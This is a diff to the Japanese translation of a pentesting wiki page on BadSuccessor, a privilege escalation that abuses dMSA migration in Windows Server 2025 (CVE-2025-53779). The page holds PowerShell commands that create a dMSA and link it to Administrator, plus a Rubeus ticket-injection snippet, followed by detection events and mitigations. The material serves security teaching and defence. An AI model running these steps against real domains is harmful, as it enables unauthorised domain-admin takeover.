@@ -1,43 +1,43 @@
-# BadSuccessor: 委任された MSA 移行の悪用による権限昇格
+# <span class="translation-source-anchor" id="badsuccessor-privilege-escalation-via-delegated-msa-migration-abuse"></span>BadSuccessor：委任 MSA 移行の悪用による権限昇格
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## 概要
+## <span class="translation-source-anchor" id="overview"></span>概要
 
-委任された Managed Service Account（**dMSA**）は、Windows Server 2025 に搭載された **gMSA** の次世代後継です。正規の移行ワークフローでは、管理者が*古い*アカウント（ユーザー、コンピューター、またはサービスアカウント）を dMSA に置き換え、権限を透過的に引き継ぐことができます。このワークフローは、`Start-ADServiceAccountMigration` や `Complete-ADServiceAccountMigration` などの PowerShell cmdlet を通じて実行され、**dMSA オブジェクト**の 2 つの LDAP 属性に依存します。
+委任型マネージド サービス アカウント（**dMSA**）は、Windows Server 2025 に搭載された **gMSA** の次世代後継です。正規の移行ワークフローでは、管理者は *古い*アカウント（ユーザー、コンピューター、またはサービス アカウント）を dMSA に置き換え、権限を透過的に引き継ぐことができます。このワークフローは、`Start-ADServiceAccountMigration` や `Complete-ADServiceAccountMigration` などの PowerShell コマンドレットを通じて実行され、**dMSA オブジェクト**の 2 つの LDAP 属性に依存します：
 
-* **`msDS-ManagedAccountPrecededByLink`** – 置き換えられる（古い）アカウントへの *DN リンク*。
+* **`msDS-ManagedAccountPrecededByLink`** – 置き換えられる（古い）アカウントへの*DN リンク*。
 * **`msDS-DelegatedMSAState`**       – 移行状態（`0` = なし、`1` = 進行中、`2` = *完了*）。<sup>[[1]](#references)</sup>
 
-攻撃者が OU 内に**任意の** dMSA を作成し、これら 2 つの属性を直接操作できる場合、LSASS と KDC は dMSA をリンク先アカウントの*後継*として扱います。その後、攻撃者が dMSA として認証すると、**リンク先アカウントのすべての権限を継承します**。Administrator アカウントをリンクした場合は、**Domain Admin** まで昇格できます。<sup>[[1]](#references)</sup>
+攻撃者が OU 内に**任意の** dMSA を作成し、これら 2 つの属性を直接操作できる場合、LSASS と KDC はその dMSA をリンク先アカウントの*後継*として扱います。その後、攻撃者が dMSA として認証すると、**リンク先アカウントのすべての権限を継承します**。Administrator アカウントがリンクされている場合は、**ドメイン管理者**にまで及びます。<sup>[[1]](#references)</sup>
 
-この手法は、2025 年に Unit 42 が **BadSuccessor** と命名しました。Microsoft は後に **CVE-2025-53779** を割り当て、**2025 年 8 月**にセキュリティ更新プログラムをリリースしました。この手法は、パッチ未適用の Windows Server 2025 環境や、危険な OU 委任の調査において、依然として重要です。<sup>[[1]](#references)[[2]](#references)[[6]](#references)</sup>
+Unit 42 は 2025 年にこの手法を **BadSuccessor** と名付けました。その後 Microsoft は、この脆弱性に **CVE-2025-53779** を割り当て、**2025 年 8 月**にセキュリティ更新プログラムをリリースしました。この手法は、未パッチの Windows Server 2025 環境や、危険な OU 委任のレビューにおいて、依然として重要です。<sup>[[1]](#references)[[2]](#references)[[6]](#references)</sup>
 
-パッチ適用済み DC でも、攻撃者がターゲットアカウントの移行属性も書き込める場合、[両側 dMSA 移行](acl-persistence-abuse/BadSuccessor.md#bettersuccessor-after-the-kdc-patch)によってターゲットアカウントが露出する可能性があります。これは、任意のターゲットを狙える元の攻撃よりも条件が限定されます。
+パッチ適用済みの DC でも、攻撃者が対象アカウントの移行属性にも書き込みできる場合、[両側での dMSA 移行](acl-persistence-abuse/BadSuccessor.md#bettersuccessor-after-the-kdc-patch)によって対象アカウントが危険にさらされる可能性があります。これは、当初の任意の対象を狙える攻撃よりも範囲が限定されています。
 
-### 攻撃の前提条件
+### <span class="translation-source-anchor" id="attack-prerequisites"></span>攻撃の前提条件
 
-1. **組織単位（OU）**内にオブジェクトを作成することが*許可されている*アカウントで、次の少なくとも 1 つを有していること。
-   * `Create Child` → **`msDS-DelegatedManagedServiceAccount`** オブジェクトクラス
-   * `Create Child` → **`All Objects`**（汎用の作成権限）
-2. LDAP および Kerberos へのネットワーク接続（標準的なドメイン参加環境／リモート攻撃）。<sup>[[1]](#references)</sup>
+1. **組織単位（OU）** 内でオブジェクトを作成することが*許可*されており、*かつ*次のうち少なくとも 1 つを持つアカウント：
+   * `Create Child` → **`msDS-DelegatedManagedServiceAccount`** オブジェクト クラス
+   * `Create Child` → **`All Objects`**（汎用作成）
+2. LDAP および Kerberos へのネットワーク接続（標準的なドメイン参加シナリオ／リモート攻撃）。<sup>[[1]](#references)</sup>
 
-## 脆弱な OU の列挙
+## <span class="translation-source-anchor" id="enumerating-vulnerable-ous"></span>脆弱な OU の列挙
 
-Unit 42 は、各 OU のセキュリティ記述子を解析し、必要な ACE を特定する PowerShell ヘルパースクリプトを公開しました。<sup>[[1]](#references)</sup>
+Unit 42 は、各 OU のセキュリティ記述子を解析し、必要な ACE を強調表示する PowerShell ヘルパー スクリプトを公開しました：<sup>[[1]](#references)</sup>
 
 ```powershell
 Get-BadSuccessorOUPermissions.ps1 -Domain contoso.local
 ```
 
-内部では、scriptは `(objectClass=organizationalUnit)` を対象にページングLDAP検索を実行し、各 `nTSecurityDescriptor` で以下を確認します。
+このスクリプトは内部で、`(objectClass=organizationalUnit)` を対象にページング LDAP 検索を実行し、各 `nTSecurityDescriptor` を確認して
 
 * `ADS_RIGHT_DS_CREATE_CHILD` (0x0001)
-* `Active Directory Schema ID: 31ed51fa-77b1-4175-884a-5c6f3f6f34e8` (object class *msDS-DelegatedManagedServiceAccount*)
+* `Active Directory Schema ID: 31ed51fa-77b1-4175-884a-5c6f3f6f34e8`（オブジェクト クラス *msDS-DelegatedManagedServiceAccount*）
 
-## Exploitation Steps
+## <span class="translation-source-anchor" id="exploitation-steps"></span>悪用手順
 
-書き込み可能なOUが特定されれば、この攻撃はLDAPへの書き込み3回だけで実行できます。<sup>[[1]](#references)</sup>
+書き込み可能な OU が特定されれば、攻撃は LDAP への 3 回の書き込みだけで実行できます。<sup>[[1]](#references)</sup>
 
 ```powershell
 # 1. Create a new delegated MSA inside the delegated OU
@@ -53,17 +53,17 @@ Set-ADServiceAccount attacker_dMSA -Add \
 Set-ADServiceAccount attacker_dMSA -Replace @{msDS-DelegatedMSAState=2}
 ```
 
-レプリケーション後、攻撃者は `attacker_dMSA$` として単純に **logon** するか、Kerberos TGT を要求できます。Windows は *置き換えられた* アカウントのトークンを構築します。<sup>[[1]](#references)</sup>
+レプリケーション後、攻撃者は単に `attacker_dMSA$` として**ログオン**するか、Kerberos TGT を要求できます。Windows は*置き換えられた*アカウントのトークンを構築します。<sup>[[1]](#references)</sup>
 
-### 自動化
+### <span class="translation-source-anchor" id="automation"></span>自動化
 
-パスワードの取得やチケット管理を含むワークフロー全体を実行する、公開されている PoC がいくつかあります。
+パスワードの取得やチケット管理を含む一連のワークフロー全体を実行する、公開済みの PoC がいくつかあります。
 
-* SharpSuccessor (C#) – [https://github.com/logangoins/SharpSuccessor](https://github.com/logangoins/SharpSuccessor)<sup>[[3]](#references)</sup>
-* BadSuccessor.ps1 (PowerShell) – [https://github.com/LuemmelSec/Pentest-Tools-Collection/blob/main/tools/ActiveDirectory/BadSuccessor.ps1](https://github.com/LuemmelSec/Pentest-Tools-Collection/blob/main/tools/ActiveDirectory/BadSuccessor.ps1)<sup>[[4]](#references)</sup>
-* NetExec module – `badsuccessor` (Python) – [https://github.com/Pennyw0rth/NetExec](https://github.com/Pennyw0rth/NetExec)<sup>[[5]](#references)</sup>
+* SharpSuccessor（C#）– [https://github.com/logangoins/SharpSuccessor](https://github.com/logangoins/SharpSuccessor)<sup>[[3]](#references)</sup>
+* BadSuccessor.ps1（PowerShell）– [https://github.com/LuemmelSec/Pentest-Tools-Collection/blob/main/tools/ActiveDirectory/BadSuccessor.ps1](https://github.com/LuemmelSec/Pentest-Tools-Collection/blob/main/tools/ActiveDirectory/BadSuccessor.ps1)<sup>[[4]](#references)</sup>
+* NetExec モジュール – `badsuccessor`（Python）– [https://github.com/Pennyw0rth/NetExec](https://github.com/Pennyw0rth/NetExec)<sup>[[5]](#references)</sup>
 
-### Post-Exploitation
+### <span class="translation-source-anchor" id="post-exploitation"></span>侵害後
 
 ```powershell
 # Request a TGT for the dMSA and inject it (Rubeus)
@@ -74,27 +74,27 @@ Rubeus ptt /ticket:<Base64TGT>
 dir \\DC01\C$
 ```
 
-## 検出とハンティング
+## <span class="translation-source-anchor" id="detection--hunting"></span>検出とハンティング
 
-OU で **Object Auditing** を有効にし、以下の Windows Security Events を監視します:<sup>[[1]](#references)[[2]](#references)</sup>
+OU で**オブジェクト監査**を有効にし、以下の Windows セキュリティイベントを監視します。<sup>[[1]](#references)[[2]](#references)</sup>
 
 * **5137** – **dMSA** オブジェクトの作成
 * **5136** – **`msDS-ManagedAccountPrecededByLink`** の変更
 * **4662** – 特定の属性の変更
   * GUID `2f5c138a-bd38-4016-88b4-0ec87cbb4919` → `msDS-DelegatedMSAState`
   * GUID `a0945b2b-57a2-43bd-b327-4d112a4e8bd1` → `msDS-ManagedAccountPrecededByLink`
-* **2946** – dMSA に対する TGT の発行
+* **2946** – dMSA への TGT 発行
 
-`4662`（属性の変更）、`4741`（コンピューター／サービスアカウントの作成）、`4624`（その後のログオン）を相関させることで、BadSuccessor の活動をすばやく検出できます。**XSIAM** などの XDR ソリューションには、すぐに使えるクエリが用意されています（参考資料を参照）。<sup>[[2]](#references)</sup>
+`4662`（属性の変更）、`4741`（コンピューター／サービスアカウントの作成）、`4624`（その後のログオン）を相関分析すると、BadSuccessor の活動をすばやく検出できます。**XSIAM** などの XDR ソリューションには、すぐに使えるクエリが付属しています（参考資料を参照）。<sup>[[2]](#references)</sup>
 
-## 緩和策
+## <span class="translation-source-anchor" id="mitigation"></span>緩和策
 
-* **CVE-2025-53779** に対する Microsoft のセキュリティ更新プログラムを適用し、すべての Windows Server 2025 ドメインコントローラーのパッチレベルを確認します。<sup>[[6]](#references)</sup>
-* **最小権限の原則**を適用し、信頼できるロールのみに *Service Account* の管理を委任します。
-* 明示的に必要としない OU から `Create Child` / `msDS-DelegatedManagedServiceAccount` を削除します。
-* 上記のイベント ID を監視し、*Tier 0 以外*の ID による dMSA の作成または編集を検知したらアラートを発報します。
+* Microsoft の **CVE-2025-53779** 向けセキュリティ更新プログラムを適用し、すべての Windows Server 2025 ドメインコントローラーのパッチレベルを確認してください。<sup>[[6]](#references)</sup>
+* **最小権限**の原則を適用し、*サービスアカウント*の管理は信頼できる役割にのみ委任してください。
+* 明示的に必要としない OU から、`Create Child` / `msDS-DelegatedManagedServiceAccount` を削除します。
+* 上記のイベント ID を監視し、*Tier 0 以外*の ID による dMSA の作成や編集を検知した場合にアラートを発報します。
 
-## 関連項目
+## <span class="translation-source-anchor" id="see-also"></span>関連項目
 
 
 {{#ref}}
@@ -103,11 +103,11 @@ golden-dmsa-gmsa.md
 
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
-- [1] [BadSuccessor: dMSA を悪用した Active Directory の権限昇格 – Akamai](https://www.akamai.com/blog/security-research/abusing-dmsa-for-privilege-escalation-in-active-directory)
-- [2] [Unit42 – 正当なアカウントが悪用されるとき: Delegated Managed Service Accounts の悪用](https://unit42.paloaltonetworks.com/badsuccessor-attack-vector/)
-- [3] [SharpSuccessor PoC](https://github.com/logangoins/SharpSuccessor)
-- [4] [BadSuccessor.ps1 – Pentest-Tools-Collection](https://github.com/LuemmelSec/Pentest-Tools-Collection/blob/main/tools/ActiveDirectory/BadSuccessor.ps1)
+- [1] [BadSuccessor: Active Directory で dMSA を悪用して権限を昇格 – Akamai](https://www.akamai.com/blog/security-research/abusing-dmsa-for-privilege-escalation-in-active-directory)
+- [2] [Unit42 – 正常なアカウントが悪用されるとき：委任されたマネージドサービスアカウントの悪用](https://unit42.paloaltonetworks.com/badsuccessor-attack-vector/)
+- [3] [SharpSuccessorのPoC](https://github.com/logangoins/SharpSuccessor)
+- [4] [BadSuccessor.ps1 – ペネトレーションテストツール集](https://github.com/LuemmelSec/Pentest-Tools-Collection/blob/main/tools/ActiveDirectory/BadSuccessor.ps1)
 - [5] [NetExec BadSuccessor モジュール](https://github.com/Pennyw0rth/NetExec/blob/main/nxc/modules/badsuccessor.py)
-- [6] [Microsoft Security Response Center – CVE-2025-53779](https://msrc.microsoft.com/update-guide/vulnerability/CVE-2025-53779)
+- [6] [マイクロソフト セキュリティ レスポンス センター – CVE-2025-53779](https://msrc.microsoft.com/update-guide/vulnerability/CVE-2025-53779)
 
 {{#include ../../banners/hacktricks-training.md}}
